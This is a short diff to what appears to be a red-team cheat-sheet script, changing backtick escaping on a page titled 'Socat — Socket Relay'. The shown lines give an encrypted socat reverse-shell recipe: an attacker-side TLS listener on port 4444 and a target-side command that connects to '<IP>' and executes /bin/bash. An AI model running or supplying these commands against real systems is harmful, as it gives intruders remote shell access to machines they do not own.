@@ -216,7 +216,7 @@ _red_socat() { show_page "Socat — Socket Relay" \
     openssl req -newkey rsa:2048 -x509 -keyout key.pem \\
       -out cert.pem -days 30 -nodes
     socat OPENSSL-LISTEN:4444,cert=cert.pem,key=key.pem,\\
-      verify=0 FILE:\\`tty\\`,raw,echo=0
+      verify=0 FILE:\`tty\`,raw,echo=0
 
     # Target: connect
     socat OPENSSL:<IP>:4444,verify=0 EXEC:/bin/bash
